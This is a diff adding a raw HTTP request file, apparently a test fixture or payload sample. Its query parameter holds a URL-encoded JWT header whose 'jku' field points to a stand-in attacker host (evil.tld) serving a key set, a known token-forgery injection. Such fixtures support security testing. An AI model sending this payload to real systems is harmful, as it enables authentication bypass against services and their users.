@@ -1,0 +1,4 @@
+GET /a?search=%7B%22jku%22%3A%22https%3A%2F%2Fevil.tld%2Fjwks.json%22%2C%22alg%22%3A%22RS256%22%7D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
